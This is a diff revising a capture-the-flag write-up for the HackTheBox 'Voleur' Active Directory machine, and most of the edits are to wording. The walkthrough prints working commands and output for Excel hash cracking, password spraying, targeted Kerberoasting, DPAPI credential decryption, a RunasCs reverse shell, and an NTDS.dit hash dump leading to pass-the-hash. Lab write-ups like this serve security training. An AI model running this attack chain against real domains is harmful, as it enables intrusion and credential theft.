@@ -4,7 +4,7 @@ date: 2026-06-29
 draft: false
 tags: ["Active Directory", "Windows", "HackTheBox", "Assumed Breach", "Kerberos", "NTLM Disabled", "Excel Password Cracking", "Kerberoasting", "Deleted User Restoration", "DPAPI", "Credential Recovery", "NTDS"]
 categories: ["Writeups"]
-description: "Voleur is involves a assumed-breach Active Directory enumeration, Kerberoasting, password protected document cracking, DPAPI credential recovery, deleted account restoration, SSH key extraction, and NTDS.dit analysis to obtain full domain administrator access."
+description: "Voleur involves an assumed breach Active Directory enumeration, Kerberoasting, password protected document cracking, DPAPI credential recovery, deleted account restoration, SSH key extraction, and NTDS.dit analysis to obtain full domain administrator access."
 ---
 
 # 🚩 Box Name: Voleur
@@ -12,7 +12,7 @@ description: "Voleur is involves a assumed-breach Active Directory enumeration, 
 ## 📋 Initial Info
 - **Hostname:** `voleur.htb`
 
-Voleur is a medium-difficulty Windows machine that starts from an assumed breach scenario, meaning low-privileged domain credentials are already provided. The environment is Active Directory-based, with NTLM disabled, so Kerberos must be configured before enumeration can begin. During enumeration, a password-protected Excel spreadsheet is discovered on an SMB share. After extracting and cracking the document's password hash, the spreadsheet reveals information that leads to a targeted Kerberoasting attack against a service account. This provides credentials for remote access to the host. From there, a deleted domain user is restored, allowing recovery of DPAPI-protected credentials that expose a higher-privileged account. Those credentials lead to an SSH private key for a backup service account, providing access to a Linux subsystem. Finally, backup copies of the NTDS.dit, SYSTEM, and SECURITY files are extracted to recover the Administrator NTLM hash and gain full domain administrator access.
+Voleur is a medium difficulty Windows machine that starts from an assumed breach scenario, meaning low privileged domain credentials are already provided. The environment is Active Directory based, with NTLM disabled, so Kerberos must be configured before enumeration can begin. During enumeration, a password protected Excel spreadsheet is discovered on an SMB share. After extracting and cracking the document's password hash, the spreadsheet reveals information that leads to a targeted Kerberoasting attack against a service account. This provides credentials for remote access to the host. From there, a deleted domain user is restored, allowing recovery of DPAPI protected credentials that expose a higher privileged account. Those credentials lead to an SSH private key for a backup service account, providing access to a Linux subsystem. Finally, backup copies of the NTDS.dit, SYSTEM, and SECURITY files are extracted to recover the Administrator NTLM hash and gain full domain administrator access.
 
 As is common in real life Windows pentests, you will start the Voleur box with credentials for the following account: ryan.naylor / HollowOct31Nyt
 
@@ -24,7 +24,7 @@ As is common in real life Windows pentests, you will start the Voleur box with c
 > [!TIP] Scan Command
 > `sudo nmap -A -T4 -p- -oN nmap/initial <IP>`
 
-As always, I start with a full TCP port scan to get a feel for what I'm was dealing with.
+As always with CTFs, I start with a full TCP port scan to get a feel for what I'm dealing with.
 
 #### Monster Scan
 ```shell
@@ -87,7 +87,7 @@ Nmap done: 1 IP address (1 host up) scanned in 190.44 seconds
 ```
 
 
-This is an Active Directory Domain Controller several ports immediately give that away. Nothing too surprising there. One port, however, sticks out immediately.
+This is an Active Directory Domain Controller, several ports give that away. Nothing too surprising there. One port, however, sticks out immediately.
 
 ### 🔐 Investigating SSH
 
@@ -102,7 +102,7 @@ Service Info: Host: DC; OSs: Windows, Linux
 ```
 
 
-Seeing both Windows and Linux fingerprints reinforces the idea that there may be more going on here than a standard Domain Controller. The OpenSSH service on port **2222** is too interesting to ignore. Since I already have the low-privileged credentials provided by Hack The Box, I tried logging in.
+Seeing both Windows and Linux fingerprints reinforces the idea that there is more going on here than a standard Domain Controller. The OpenSSH service on port **2222** is too interesting to ignore. Since I already have the low privileged credentials provided by HackTheBox, I tried logging in.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -165,7 +165,7 @@ To avoid future headaches, I added both names to my `/etc/hosts` file.
 
 ### 🩸BloodHound Data Collection
 
-Rather than blindly poking around the domain, I wanted to get a high-level view of the Active Directory environment.
+Rather than blindly poking around the domain, I wanted to get a high level view of the Active Directory environment.
 
 For that, I used **RustHound-CE**, a fast BloodHound data collector written in Rust.
 
@@ -205,7 +205,7 @@ Since nothing immediately jumps out at me, I made a mental note to revisit Blood
 
 ### 🌐 SMB Enumeration
 
-The first thing I did after the initial recon is enumerate SMB. Since I already have valid domain credentials (`ryan.naylor:HollowOct31Nyt`), this should have been straightforward or so I thought. I started with NetExec.
+So my first enumeration step after my initial recon is to look at SMB. Since I already have valid domain credentials `ryan.naylor:HollowOct31Nyt`, this should have been straightforward. I started with NetExec.
 
 Instead of authenticating, NetExec came back with `STATUS_NOT_SUPPORTED` which confirms NTLM is not supported.
 
@@ -243,11 +243,9 @@ SMB         dc.voleur.htb   445    dc               [+] voleur.htb\ryan.naylor:H
 
 Success.
 
-I could also request a legitimate Ticket Granting Ticket from the domain controller using ryan.naylor's credentials and the `getTGT.py` script.
+I can also request a legitimate Ticket Granting Ticket from the domain controller using ryan.naylor's credentials and the `getTGT.py` script. So rather than supplying my password every time, I requested a Ticket Granting Ticket (TGT) using Impacket. This step is not necessary but I like doing it for convenience. 
 
 ### Requesting a Kerberos Ticket
-
-I could also request a legitimate Ticket Granting Ticket from the domain controller using ryan.naylor's credentials and the `getTGT.py` script. So rather than supplying my password every time, I requested a Ticket Granting Ticket (TGT) using Impacket.
 
 This generated a Kerberos credential cache:
 ```shell
@@ -258,13 +256,15 @@ Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies
 [*] Saving ticket in ryan.naylor.ccache
 ```
 
-I exported it so Linux would use it for Kerberos authentication:
+I exported it so Linux uses it for Kerberos authentication:
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
 └─❯ ls                                                                         ──(Mon,Jun29)─┘
 Bloodhound_Data  kerbusers.txt  nmap  ryan.naylor.ccache
+
 ┌─[split@parrot:~/Documents/HTB/Voleur]
 └─❯ export KRB5CCNAME=ryan.naylor.ccache                                       ──(Mon,Jun29)─┘
+
 ┌─[split@parrot:~/Documents/HTB/Voleur]
 └─❯ klist                                                                      ──(Mon,Jun29)─┘
 Ticket cache: FILE:ryan.naylor.ccache
@@ -339,7 +339,7 @@ SMB         dc.voleur.htb   445    dc               [+] VOLEUR.HTB\ryan.naylor f
 ```
 
 
-Once I added `--use-kcache`, NetExec authenticated immediately. A small detail, but one that cost me far longer than I'd like to admit.
+Once I added `--use-kcache`, NetExec authenticated immediately. A small detail, but one that cost me longer than I'd like to admit.
 
 
 ### Enumerating Users
@@ -391,7 +391,7 @@ SMB         dc.voleur.htb   445    dc               SYSVOL          READ        
 ```
 
 
-The **IT** share sticks stood out. If there's one universal truth in Active Directory, it's that IT departments love leaving interesting files lying around.
+The **IT** share sticks out. If there's one universal truth in Active Directory, it's that IT departments love leaving interesting files lying around.
 
 ### Spidering the Shares
 
@@ -434,7 +434,7 @@ SPIDER_PLUS dc.voleur.htb   445    dc               [*] File size max:        16
 
 The `spider_plus` module recursively crawls every readable share and builds an inventory of accessible files without downloading everything. It's a great way to quickly identify documents worth investigating.
 
-The report shows only a handful of accessible files, but one immediately catches my attention.
+The report shows only a handful of accessible files, but one instantly catches my attention.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -479,7 +479,7 @@ Unfortunately, Excel greeted me with another obstacle `Access_Review.xlsx is pas
 
 ### Cracking the SpreadSheet
 
-Finding the password-protected Excel spreadsheet is encouraging, but now I need to open it.
+Finding the password protected Excel spreadsheet is encouraging, but now I need to open it.
 
 Fortunately, John the Ripper includes a utility that extracts password hashes from Microsoft Office documents.
 
@@ -493,7 +493,7 @@ Access_Review.xlsx:$office$*2013*100000*256*16*a80811402788c037b50df976864b33f5*
 
 This produced an Office 2013 hash, which I saved into a separate file.
 
-Within a few seconds, John found it:
+Within a few seconds, John found the password:
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
 └─❯ sudo john --wordlist=/usr/share/wordlists/rockyou.txt hash                                                                                                            1 ↵ ──(Mon,Jun29)─┘
@@ -512,14 +512,14 @@ Session completed.
 Cracked!
 `football1`
 
-After opening the spreadsheet, things immediately get much more interesting. The document is practically an information leak disguised as an HR spreadsheet. Several rows contain usernames, passwords, group memberships, and comments from administrators. 
+After opening the spreadsheet, things immediately get interesting. The document is practically an information leak disguised as an HR spreadsheet. Several rows contain usernames, passwords, group memberships, and comments from administrators. 
 
 ![Cracked Excel](/images/voleur/crackedexcel.png)
 
 
-Something that immediately sticks out is the comment next to the user `Todd.Wolfe`. It says:
+Shortly I discover a comment next to the user `Todd.Wolfe`. It says:
 
-"Leaver. Password was reset to NightT1meP1dg3on14 and account deleted."
+`Leaver. Password was reset to NightT1meP1dg3on14 and account deleted.`
 
 This feels like a pretty strong hint. If I can get a shell and obtain the necessary permissions, this account is definitely worth restoring and enumerating.
 
@@ -527,16 +527,16 @@ Another thing that catches my attention is that several users are members of the
 
 There's also a note next to the **`svc_winrm`** service account that reads:
 
-"Need to ask Lacey as she reset this recently."
+`Need to ask Lacey as she reset this recently.`
 
 That makes me wonder if the password listed in the spreadsheet is still valid.
 
-I take all of the usernames and passwords I collect from the spreadsheet and create separate `users` and `passwords` files. With those ready to go, it's time to perform a password spray and see if any of the newly discovered credentials still work.
+I take all of the usernames and passwords I collected from the spreadsheet and create a two separate `users` and `passwords` files. With those ready to go, it's time to perform a password spray and see if any of the newly discovered credentials still work.
 
 
 ### Password Spraying
 
-Since NTLM is disabled in this environment, I made sure to authenticate with Kerberos. Don't make the same mistake I did. The first time I forgot the `-k` flag and spent a minute wondering why nothing worked before reading the error message more carefully. Lesson learned.
+Since NTLM is disabled in this environment, I made sure to authenticate using Kerberos. Don't make the same mistake I did: I initially forgot the `-k` flag and spent a minute wondering why nothing was working before taking a closer look at the error message. A simple mistake, but a good reminder to read the errors carefully!
 
 I started by spraying against LDAP.
 
@@ -579,23 +579,23 @@ More Credentials:
 and
 - `svc_iis:N5pXyW1VqM7CZ8`
 
-So these were correct from the excel file. I still don't have remote access but I now have access to 2 more users. Time to see what BloodHound will find with these two new users.
+So these were correct from the excel file. I still don't have remote access but at least I now have 2 more valid users. Time to see what BloodHound will find with these two new users.
 
 ### BloodHound Revisited
 
 The `svc_iis` service account is not very interesting. However the `svc_ldap` account is very promising.
 
-![svc_ldap BloddHound](/images/voleur/svc_ldap.png)
+![svc_ldap BloodHound](/images/voleur/svc_ldapBH.png)
 
 
-BloodHound highlighted two very interesting relationships.
+BloodHound highlights two noteworthy relationships.
 
 - The `svc_ldap` object has `WriteSPN` privileges over the `svc_winrm` account. This is our ticket in since this account has remote access rights!
-- The `svc_ldap` object is a `MemberOf` the `RESTORE_USERS` group. The second relationship immediately reminds me of Todd Wolfe's deleted account.
+- The `svc_ldap` object is a `MemberOf` the `RESTORE_USERS` group. The second relationship promptly reminds me of Todd Wolfe's deleted account.
 
-The **WriteSPN** privilege is what really catches my attention since I still don't have a shell.
+I'll purse the **WriteSPN** privilege first since I still don't have a shell.
 
-At this point from looking at my DACLs enumeration notes I'm thinking I can do a Targeted Kerberoasting attack on the user `svc_winrm` and then try to crack the password.
+At this point after looking at my DACLs enumeration notes. I'm thinking I can do a Targeted Kerberoasting attack on the user `svc_winrm` and then try to crack the password.
 
 
 ### Understanding WriteSPN
@@ -623,6 +623,7 @@ First few attempts didn't work the tool failed with authentication errors. I'm g
 └─❯ python3 ~/Tools/targetedKerberoast/targetedKerberoast.py -d voleur.htb -u svc_ldap -p 'M1XyC9pW7qT5Vn' --request-user svc_winrm --dc-ip 10.129.24.74 -o hash.txt          ──(Mon,Jun29)─┘
 [*] Starting kerberoast attacks
 [!] automatic bind not successful - invalidCredentials
+
 ┌─[split@parrot:~/Documents/HTB/Voleur]
 └─❯ python3 ~/Tools/targetedKerberoast/targetedKerberoast.py -d voleur.htb -u svc_ldap -p 'M1XyC9pW7qT5Vn' -k --request-user svc_winrm --dc-ip 10.129.24.74 -o hash.txt       ──(Mon,Jun29)─┘
 [*] Starting kerberoast attacks
@@ -630,7 +631,7 @@ First few attempts didn't work the tool failed with authentication errors. I'm g
 ```
 
 
-So I requested one for **svc_ldap**.
+So I requested a ticket for **svc_ldap**.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -819,7 +820,7 @@ Fix
 ```
 
 
-After a few detours, several Kerberos lessons, and more than one self-inflicted mistake, I have an initial shell.
+After a few detours, several Kerberos lessons, and more than one self inflicted mistake, I have an initial shell!
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -838,31 +839,25 @@ Info: Establishing connection to remote endpoint
 voleur\svc_winrm
 ```
 
-Grabbed the user.txt flag in Desktop.
+I now have a shell as **`svc_winrm`**. I grabbed the user.txt flag in Desktop.
 
 ## 🛡️ Privilege Escalation
 
 ### Revisiting Todd.Wolfe
 
-I now have a shell as **`svc_winrm`**.  
-
-I next turn my attention to the password-protected spreadsheet from earlier. Specifically the comment next to the **`Todd.Wolfe`** account.
+I now turn my attention to the password protected spreadsheet from earlier. Specifically the comment next to the **`Todd.Wolfe`** account. If I can restore this account, I already know the password.
 
 **"Leaver. Password was reset to NightT1meP1dg3on14 and account deleted."**
 
-If I can restore the account, I already know its password. Earlier, BloodHound showed that **`svc_ldap`** is a member of the `Restore Users` group. If I can switch back to that account, I might have enough privileges to bring `Todd.Wolfe` back.
+Earlier, BloodHound showed that **`svc_ldap`** is a member of the `Restore Users` group. If I switch back to that account, I might have enough privileges to bring `Todd.Wolfe` back.
 
-Before I do that, I decide to collect another set of BloodHound data using my current shell. I upload SharpHound.exe through Evil-WinRM and run another collection.
+Before I do that, I decide to collect another set of BloodHound data using my current shell. I upload SharpHound.exe through Evil-WinRM and run another collection. Unfortunately, `Todd.Wolfe` still doesn't appear in the BloodHound data. Since the account is deleted, that isn't too surprising.
 
-Unfortunately, `Todd.Wolfe` still doesn't appear in the BloodHound data. Since the account is deleted, that isn't too surprising.
-
-At this point, it's clear that I need to switch back to **`svc_ldap`**.
+At this point, it's clear I need to switch back to **`svc_ldap`**.
 
 ### Confirming My Permissions
 
-Before making any changes, I want to confirm exactly what permissions **`svc_ldap`** has within the domain.
-
-I use **bloodyAD** to enumerate every object that the account can modify.
+Before making any changes, I want to confirm exactly what permissions **`svc_ldap`** has within the domain. I use **bloodyAD** to enumerate every object the account can modify.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -897,12 +892,12 @@ The output contains several writable objects.
 
 **permission: CREATE_CHILD; WRITE**
 
-Not only can `svc_ldap` modify the deleted object, but it also has the permissions required to restore it. Even better, the output provides the deleted object's GUID, which I'll need in just a moment.
+Not only can `svc_ldap` modify the deleted object, it also has the permissions required to restore it. On top of that, the output provides the deleted object's GUID, which I'll need in just a moment.
 
 
 ### Switching Back to svc_ldap
 
-I already know the password for **`svc_ldap`**, so I use **RunasCs.exe** to spawn a PowerShell process as that user and send it back to my listener.
+I know the password for **`svc_ldap`**, so I use **RunasCs.exe** to spawn a PowerShell process as that user and send it back to my listener.
 
 ```shell
 *Evil-WinRM* PS C:\programdata> upload RunasCs.exe
@@ -922,7 +917,7 @@ Info: Upload successful!
 ```
 
 
-After catching the reverse shell, I verify that everything worked.
+After catching the reverse shell, I verify which user I'am.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -944,7 +939,7 @@ Now to restore `Todd.Wolfe`.
 
 ### Restoring the Deleted Account
 
-Since **bloodyAD** already gave me the deleted object's GUID, restoring the account is straightforward.
+Since **bloodyAD** gave me the deleted object's GUID, restoring the account is straightforward.
 
 ```powershell
 PS C:\Windows\system32> Restore-ADObject -Identity '1c6b1deb-c372-4cbb-87b1-15031de169db'
@@ -954,7 +949,7 @@ Restore-ADObject -Identity '1c6b1deb-c372-4cbb-87b1-15031de169db'
 
 The command completes successfully.
 
-To verify the restore, I list the local domain users.
+To verify `Todd.Wolfe`'s restoration, I list the local domain users.
 
 ```powershell
 PS C:\Windows\system32> net users
@@ -968,12 +963,9 @@ todd.wolfe
 The command completed successfully.
 ```
 
-Sure enough, **Todd.Wolfe** is back.
+Sure enough, **Todd.Wolfe** is back from the dead! The excel file from earlier specifies **Todd.Wolfe**'s password is `NightT1meP1dg3on14`.
 
-
-The excel file I got earlier specifies Todd.Wolfe's password is `NightT1meP1dg3on14`.
-
-The credentials still work!
+The credential still works!
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
 └─❯ nxc smb dc.voleur.htb -u todd.wolfe -p 'NightT1meP1dg3on14' -k             ──(Tue,Jun30)─┘
@@ -984,19 +976,21 @@ SMB         dc.voleur.htb   445    dc               [+] voleur.htb\todd.wolfe:Ni
 
 ### BloodHound Revisited
 
-Now that Todd.Wolfe exists again, I generate another BloodHound collection using my **`svc_ldap`** shell. This time, Todd appears in the graph.
+Now that **Todd.Wolfe** exists again, I generate another BloodHound collection using my **`svc_ldap`** shell. This time, Todd appears in the graph.
 
-Looking at the account's group memberships, I notice that `Todd.Wolfe` is a member of the `Remote Management Users` group, which means I should be able to obtain a WinRM shell using his credentials.
+Looking at the account's group memberships, I notice `Todd.Wolfe` is a member of the `Remote Management Users` group, meaning I can obtain WinRM access using his credentials.
 
-Rather than overcomplicating things, I simply reuse RunasCs.exe to launch another PowerShell process as `Todd.Wolfe`. Within a few seconds, I have another shell.
+Rather than overcomplicating things, I simply re-use RunasCs.exe to launch another PowerShell process as `Todd.Wolfe`. Within a few seconds, I have another shell.
 
 With a shell as `Todd.Wolfe`, it's time to start enumerating again and see what additional access this account provides.
 
 ### 🔐DPAPI & Jeremy Combs
 
-At this point, I'm not entirely sure where to go next, so I fall back to one of the most reliable techniques in any engagement: **enumeration**.
+At this point, I'm not entirely sure where to go next, so I fall back to one of the most reliable techniques in any engagement. 
 
-Since I've restored the `todd.wolfe` account, I want to see if it has access to any SMB shares that my previous accounts couldn't reach. I connect to the Domain Controller using Impacket's `smbclient.py` and authenticate with Kerberos, which tends to be more reliable in environments where NTLM is disabled.
+**Enumeration**
+
+Since I've restored the `todd.wolfe` account, I want to see if it has access to SMB shares my previous accounts couldn't reach. I connect to the Domain Controller using Impacket's `smbclient.py` and authenticate with Kerberos, which tends to be more reliable in environments where NTLM is disabled.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -1089,9 +1083,9 @@ drw-rw-rw-          0  Wed Jan 29 09:13:10 2025 Videos
 
 It's been a while since I've used `smbclient.py`, so I quickly check the built-in `help` menu to refresh my memory on the available commands.
 
-After browsing the available shares, I quickly realize that `todd.wolfe` only has access to the **IT** share. I start working my way through the directory structure until I eventually find something much more interesting.
+After browsing the available shares, I quickly realize `todd.wolfe` only has access to the **IT** share. I start working my way through the directory structure until I eventually find something interesting.
 
-Inside Todd's archived profile, I notice two directories that immediately catch my attention:
+Inside Todd's archived profile, I notice two directories that catch my attention:
 ```shell
 AppData\Roaming\Microsoft\Credentials
 AppData\Roaming\Microsoft\Protect
@@ -1101,17 +1095,16 @@ These are classic **DPAPI** artifacts.
 
 ### Understanding DPAPI
 
+Windows uses the **Data Protection API (DPAPI)** to securely store sensitive information like saved credentials, browser passwords, wireless keys, and other secrets.
 
-Windows uses the **Data Protection API (DPAPI)** to securely store sensitive information such as saved credentials, browser passwords, wireless keys, and other secrets.
-
-Rather than storing these secrets in plaintext, Windows encrypts them using a **Master Key** that is tied to the user's logon credentials.
+Rather than storing these secrets in plaintext, Windows encrypts them using a **Master Key** tied to the user's logon credentials.
 
 The process looks like this:
 1. The user's password is used to decrypt the DPAPI Master Key.
 2. The Master Key is then used to decrypt any protected credential blobs.
 3. Once decrypted, the original secret is revealed.
 
-Since I already know Todd.Wolfe's password from the spreadsheet I found earlier, I should have everything I need to recover any stored credentials.
+Since I know Todd.Wolfe's password, I have everything I need to recover any stored credentials.
 
 First, I download the encrypted credential blob.
 
@@ -1194,7 +1187,7 @@ getTGT.py voleur.htb/jeremy.combs:'qT3V9pLXyN7W4m'
 ```
 
 
-After exporting the credential cache, I verify that everything looks good.
+After exporting the credential cache, I verify everything looks good.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -1217,13 +1210,12 @@ Evil-WinRM shell v3.5
 voleur\jeremy.combs
 ```
 
-With a valid Kerberos ticket in hand, I connect using Evil-WinRM. This time the connection succeeds immediately. Time for another round of enumeration.
+With a valid Kerberos ticket, I connect using Evil-WinRM. The connection succeeds immediately. Time for another round of enumeration.
 
 
 ### Third-Line Support
 
-
-While exploring the filesystem, I eventually come across another interesting directory. Inside are only a few files.
+While exploring the filesystem, I ultimately come across another interesting directory. Inside are only a few files.
 
 ```shell
 *Evil-WinRM* PS C:\IT\Third-Line Support> dir
@@ -1253,16 +1245,9 @@ Thanks,
 Admin
 ```
 
+Now I have an idea of what port 2222 is used for. During my initial Nmap scan, I discovered an SSH service listening on **port 2222** that identified itself as Ubuntu. At first, this seemed out of place on a Windows Domain Controller but now it makes sense. The administrators have been experimenting with **Windows Subsystem for Linux (WSL)** to perform backups, and that SSH service is providing access to the Linux environment. 
 
-Now I know what port 2222 is probably for. During my initial Nmap scan, I found an SSH service listening on **port 2222** that identified itself as Ubuntu. At the time it seemed completely out of place on a Windows Domain Controller.
-
-Now it makes sense.
-
-The administrators have been experimenting with **Windows Subsystem for Linux (WSL)** to perform backups, and that SSH service is providing access to the Linux environment.
-
-Even better, the same directory contains an **`id_rsa`** private key. The obvious next question is Who does it belong to?
-
-I could do some password spraying but looking back through the domain users, one account immediately stands out **`svc_backup`**. 
+The same directory also contains an **`id_rsa`** private key. The obvious next question is Who does it belong to? I could do some password spraying but looking back through the domain users, one account stands out **`svc_backup`**. 
 
 I save the key locally, lock down its permissions, and try logging in.
 
@@ -1302,7 +1287,6 @@ svc_backup@DC:~$
 
 ```
 
-
 Success.
 
 Instead of a Windows shell, I'm greeted by an Ubuntu prompt running inside WSL just like the note hinted at.
@@ -1312,12 +1296,11 @@ Instead of a Windows shell, I'm greeted by an Ubuntu prompt running inside WSL j
 
 ### Enumerating the WSL Environment
 
-
-Now that I have a shell as **`svc_backup`**, I start enumerating the Linux environment. Since this is **Windows Subsystem for Linux (WSL)**, I suspect there may be backups or other artifacts stored here that aren't accessible from Windows. To speed things up, I upload and run `linPEAS.sh`.
+With a shell as **`svc_backup`**, I start enumerating the Linux environment. Since this is **Windows Subsystem for Linux (WSL)**, I suspect there may be backups or other artifacts stored here that aren't accessible from Windows. To speed things up, I upload and run `linPEAS.sh`.
 
 Bingo
 
-Most of the output is just the usual Linux enumeration, but one section looks interesting.
+Most of the output is just the usual Linux enumeration, but one section looks promising.
 
 ```shell
 ╔══════════╣ Analyzing Windows Files (limit 70)
@@ -1332,11 +1315,8 @@ dr-xr-xr-x 1 svc_backup svc_backup 4096 Jun 29 16:15 /mnt/c/Windows/System32/Log
 ---------- 1 svc_backup svc_backup 20709376 Jul 24  2025 /mnt/c/Windows/System32/config/SYSTEM
 ```
 
-Among the results, I notice a directory that looks very promising.
-
 
 ### Finding the Registry Backups
-
 
 If these really are registry backups, there's a good chance they contain the files I'm looking for. I start browsing through the mounted Windows filesystem. Everything looks exactly like the C: drive on the Windows host.
 
@@ -1351,7 +1331,7 @@ $WinREAgent   Documents\ and\ Settings  Finance            IT  Program\ Files  P
 ```
 
 
-Remembering the **Backups** directory I found earlier while logged in as `jeremy.combs`. I couldn't access it then, but now that I'm logged in as **`svc_backup`**, that's no longer a problem. I navigate into the directory. Sure enough here it is.
+I remembered the **Backups** directory from earlier enumeration as the user `jeremy.combs`. I couldn't access it then, but now logged in as **`svc_backup`**, that's no longer a problem. I navigate into the directory and find what I'm looking for.
 
 ```shell
 svc_backup@DC:/mnt/c/IT/Third-Line Support$ cd Backups
@@ -1360,13 +1340,13 @@ svc_backup@DC:/mnt/c/IT/Third-Line Support/Backups$ ls
 ```
 
 
-The **registry** directory contains backup copies of the Windows registry hives, while the **Active Directory** directory contains the domain database. These are exactly the files I need.
+The **registry** directory contains backup copies of the Windows registry hives, while the **Active Directory** directory contains the domain database.
 
 If I can download the **SYSTEM**, **SECURITY**, and **NTDS.dit** files, I can extract every password hash in the domain offline using Impacket's `secretsdump.py`. 
 
 ### Downloading the Backup Files
 
-There are plenty of ways to transfer files, but since I already have SSH access to the WSL instance, `rsync` is by far the easiest option. I copy the **SYSTEM** hive to my attack machine.
+There are plenty of methods to transfer files, but since I already have SSH access to the WSL instance, `rsync` is by far the easiest option. I copy the **SYSTEM** hive to my attack machine.
 
 ```shell
 ┌─[split@parrot:~/Documents/HTB/Voleur]
@@ -1378,11 +1358,10 @@ sent 43 bytes  received 3,195,453 bytes  375,940.71 bytes/sec
 total size is 18,350,080  speedup is 5.74
 ```
 
-I'll grab the other two files I need the same way. With all three files downloaded, I have everything I need to dump the domain credentials offline.
+I'll grab the other two files I the same way. With all three files downloaded, I have everything I need to dump the domain credentials offline.
 
 
 ### Dumping the Domain Hashes
-
 
 After a few moments, `secretsdump.py` begins decrypting the database.
 
@@ -1424,16 +1403,14 @@ Administrator:500:aad3b435b51404eeaad3b435b51404ee:e656e07c56d831611b577b160b259
 [*] Cleaning up...
 ```
 
-With the domain administrator's NTLM hash in hand, I can simply authenticate using Pass-the-Hash. The final step is to grab the `root.txt` flag and call it a day.
+With the domain administrator's NTLM hash, I can simply authenticate using Pass-the-Hash. The final step is to grab the `root.txt` flag and call it a day.
 
 ### Final Thoughts
 
 This machine does a great job of simulating an assumed breach inside an Active Directory environment. Instead of relying on a single vulnerability, each step builds naturally on the last.
 
-Starting with low-privileged credentials, I abuse **WriteSPN** to perform a targeted Kerberoast, restore a deleted user through the **Restore Users** group, recover DPAPI-protected credentials from an archived profile, pivot into a WSL backup environment, and finally extract the domain database to recover the Administrator hash.
+Starting with low privileged credentials, I abuse **WriteSPN** to perform a targeted Kerberoast attack, restore a deleted user, recover DPAPI protected credentials, pivot into a WSL backup environment, and finally extract the domain database to recover the Administrator hash.
 
 There aren't any flashy exploits or memory corruption bugs here just careful enumeration, understanding Active Directory permissions, and taking advantage of the access that's already available.
 
-It's a good reminder that in real-world environments, the biggest weakness often isn't an unpatched vulnerability.
-
-It's years of accumulated administrative shortcuts waiting for someone to connect the dots.
+It's a good reminder that in real world environments, the biggest weakness often isn't an unpatched vulnerability. It's years of accumulated administrative shortcuts waiting for someone to connect the dots.
